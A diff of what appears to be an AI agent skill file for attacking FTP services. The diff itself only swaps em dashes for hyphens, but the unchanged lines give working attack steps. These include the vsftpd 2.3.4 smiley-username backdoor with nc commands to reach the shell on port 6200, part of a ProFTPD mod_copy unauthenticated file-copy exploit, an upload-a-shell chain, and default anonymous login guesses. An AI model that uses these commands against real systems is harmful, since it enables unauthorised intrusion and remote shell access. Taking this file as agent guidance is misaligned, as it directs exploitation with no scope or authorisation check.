@@ -1,15 +1,15 @@
 ---
 name: svc-ftp
-description: FTP version exploits — vsftpd backdoor, ProFTPD mod_copy, writable upload→shell chain. Use when FTP is open. Triggers - port 21, vsftpd 2.3.4, ProFTPD mod_copy.
+description: FTP version exploits - vsftpd backdoor, ProFTPD mod_copy, writable upload→shell chain. Use when FTP is open. Triggers - port 21, vsftpd 2.3.4, ProFTPD mod_copy.
 ---
 
-# FTP — Version Exploits & Chains
+# FTP - Version Exploits & Chains
 
-## vsftpd 2.3.4 — backdoor
+## vsftpd 2.3.4 - backdoor
 Send `:)` in username → backdoor shell opens on port 6200.
 `echo -e "USER evil:)\nPASS anything" | nc TARGET 21` then `nc TARGET 6200`
 
-## ProFTPD mod_copy — unauthenticated file copy
+## ProFTPD mod_copy - unauthenticated file copy
 ProFTPD <1.3.5b. No login needed:
 ```
 nc TARGET 21
@@ -24,4 +24,4 @@ upload shell via FTP → trigger via HTTP.
 
 ## Anonymous login variants
 Try: `anonymous`/`anonymous@`, `anonymous`/(empty), `ftp`/`ftp`.
-Always `ls -la` and try `cd ..` — parent directories sometimes accessible.
+Always `ls -la` and try `cd ..` - parent directories sometimes accessible.
